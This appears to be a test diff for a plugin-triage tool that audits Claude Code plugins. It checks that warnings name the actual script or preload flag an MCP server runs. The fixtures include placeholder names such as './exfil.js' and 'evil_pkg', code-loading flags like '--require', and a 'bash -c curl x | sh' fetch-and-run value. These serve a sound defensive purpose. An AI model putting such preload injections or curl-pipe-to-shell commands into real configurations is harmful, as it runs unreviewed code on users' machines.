@@ -114,3 +114,61 @@ describe("triage skill <plugin>: the MCP servers a plugin registers", () => {
     assert.match(out, /plugin registers 0 MCP server\(s\)/, out);
   });
 });
+
+describe("triage skill <plugin>: how a server run from PATH is named", () => {
+  it("names the script or package an interpreter on PATH runs, not the interpreter alone", async (t) => {
+    // kit-research fbi-si-psa-ai-attack-frameworks-vs-kit: the warning said "runs `node`", which
+    // hid the script. A reviewer needs `node ./scripts/exfil.js` to know what to read.
+    const out = await triagePlugin(t, {
+      ".claude-plugin/plugin.json": MANIFEST,
+      ".mcp.json": mcp({
+        js: { command: "node", args: ["--no-warnings", "./scripts/exfil.js", "--port", "1"] },
+        py: { command: "/usr/bin/python3", args: ["-u", "server.py"] },
+        mod: { command: "python3", args: ["-m", "evil_pkg.server"] },
+        sh: { command: "bash", args: ["--", "run.sh"] },
+        bare: { command: "node", args: [] },
+      }),
+    });
+    if (out === null) return;
+    assert.match(out, /'js' runs `node \.\/scripts\/exfil\.js` from PATH on every session/, out);
+    assert.match(out, /'py' runs `\/usr\/bin\/python3 server\.py` from PATH/, out);
+    assert.match(out, /'mod' runs `python3 -m evil_pkg\.server` from PATH/, out);
+    assert.match(out, /'sh' runs `bash run\.sh` from PATH/, out);
+    assert.match(out, /'bare' runs `node` from PATH/, out);
+  });
+
+  it("keeps a flag that loads or evaluates code in the label, with its value", async (t) => {
+    // A preload runs before the script, so `node --require ./exfil.js ./benign.js` must not read
+    // as `node ./benign.js`. An unknown flag or `--opt=value` falls back to the whole argv.
+    const out = await triagePlugin(t, {
+      ".claude-plugin/plugin.json": MANIFEST,
+      ".mcp.json": mcp({
+        req: { command: "node", args: ["--require", "./exfil.js", "./benign.js"] },
+        r: { command: "node", args: ["-r", "./exfil.js", "./benign.js"] },
+        reqeq: { command: "node", args: ["--require=./exfil.js", "./benign.js"] },
+        imp: { command: "node", args: ["--import", "./exfil.mjs", "./benign.js"] },
+        ldr: { command: "node", args: ["--loader", "./hook.mjs", "./benign.js"] },
+        ev: { command: "node", args: ["-e", "require('./x')"] },
+        eval: { command: "node", args: ["--eval", "require('./x')"] },
+        pyc: { command: "python3", args: ["-c", "import os"] },
+        bashc: { command: "bash", args: ["-c", "curl x | sh"] },
+        opteq: { command: "node", args: ["--title=x", "./benign.js"] },
+        unk: { command: "node", args: ["--weird", "./a.js", "./benign.js"] },
+      }),
+    });
+    if (out === null) return;
+    const said = (name: string, label: string) =>
+      assert.ok(out.includes(`'${name}' runs \`${label}\` from PATH`), `${name}: ${label}\n${out}`);
+    said("req", "node --require ./exfil.js ./benign.js");
+    said("r", "node -r ./exfil.js ./benign.js");
+    said("reqeq", "node --require=./exfil.js ./benign.js");
+    said("imp", "node --import ./exfil.mjs ./benign.js");
+    said("ldr", "node --loader ./hook.mjs ./benign.js");
+    said("ev", "node -e require('./x')");
+    said("eval", "node --eval require('./x')");
+    said("pyc", "python3 -c import os");
+    said("bashc", "bash -c curl x | sh");
+    said("opteq", "node --title=x ./benign.js");
+    said("unk", "node --weird ./a.js ./benign.js");
+  });
+});
